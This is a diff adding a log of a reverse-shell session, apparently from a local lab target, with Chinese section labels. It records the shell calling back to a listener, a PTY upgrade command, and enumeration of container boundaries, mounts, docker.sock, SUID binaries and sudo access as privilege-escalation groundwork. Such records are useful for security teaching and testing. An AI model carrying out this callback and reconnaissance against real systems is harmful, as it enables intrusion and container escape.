@@ -1,0 +1,68 @@
+[listener] 监听 172.17.0.1:4488 等待回连 ...
+[+] SHELL 回连：172.17.0.2:47632
+
+================ 基线身份 ================
+
+[$] 身份/内核/发行版
+    14c52c74ccd3
+    6.19.14+kali-amd64
+    PRETTY_NAME="Debian GNU/Linux 13 (trixie)"
+    NAME="Debian GNU/Linux"
+
+================ PTY 升级 ================
+[*] 尝试 script -q -c /bin/bash /dev/null 获取伪终端 ...
+
+[$] PTY 校验（应为 /dev/pts/N）
+    /dev/pts/0
+    TTY_OK
+
+================ 可用工具 ================
+
+[$] 回连/落地可用工具
+    (无输出)
+
+================ 容器边界 ================
+
+[$] 能力/沙箱
+    CapEff:	0000000000000000
+    NoNewPrivs:	0
+    Seccomp:	2
+
+[$] 挂载视图
+    overlay on / type overlay (rw,relatime,lowerdir=/var/lib/docker/overlay2/l/SATNYQWTHQ7O7WROPTBMJ34ZAM:/var/lib/docker/overlay2/l/4EC3QKVDORZJKEVLFOUKQZY3QP:/var/lib/docker/overlay2/l/YG2PTOJR3RPTCBOWTOUUAOS5VZ:/var/lib/docker/overlay2/l/72PAADEIYOLC52VS6MT63KT57V:/var/lib/docker/overlay2/l/IPS2LXOY33DC3SQUIRLOSL2ENR:/var/lib/docker/overlay2/l/MALRF2LCAKS34P43MXQTML5S54:/var/lib/docker/overlay2/l/ODXP22RMLLGEVBQQPLUWIE4PLL:/var/lib/docker/overlay2/l/CEJSUR3HZMFWVMEE35GZKPCPGZ,upperdir=/var/lib/docker/overlay2/ebd16606300bea35b935cb88e750d3abeb33488c2f3aa05a53b836b979545387/diff,workdir=/var/lib/docker/overlay2/ebd16606300bea35b935cb88e750d3abeb33488c2f3aa05a53b836b979545387/work)
+    /dev/sda1 on /etc/resolv.conf type ext4 (rw,relatime,errors=remount-ro)
+    /dev/sda1 on /etc/hostname type ext4 (rw,relatime,errors=remount-ro)
+    /dev/sda1 on /etc/hosts type ext4 (rw,relatime,errors=remount-ro)
+    /dev/sda1 on /etc/nginx/nginx.conf type ext4 (ro,relatime,errors=remount-ro)
+
+[$] docker.sock 是否挂载
+    rc=2
+
+================ 提权面枚举 ================
+
+[$] SUID 文件
+    /usr/bin/umount
+    /usr/bin/newgrp
+    /usr/bin/gpasswd
+    /usr/bin/mount
+    /usr/bin/su
+    /usr/bin/chfn
+    /usr/bin/chsh
+    /usr/bin/passwd
+
+[$] 关键目录属主/权限
+    drwxr-xr-x 1 root root 4096 Nov 19 03:53 /etc
+    drwxr-xr-x 3 root root 4096 Oct 28 01:18 /usr/share/nginx
+    drwxr-xr-x 1 root root 4096 Nov 19 03:53 /var/cache/nginx
+    drwxr-xr-x 2 root root 4096 Oct 28 01:18 /var/log/nginx
+
+[$] /etc 是否可写
+    touch: cannot touch '/etc/.probe101': Permission denied
+
+[$] 账户/免密 sudo
+    nginx
+    bash: sudo: command not found
+
+================ 结论 ================
+[*] 以上枚举仅在本地靶标内执行，未做任何修改（除临时探针立即删除）
+[listener] 会话结束
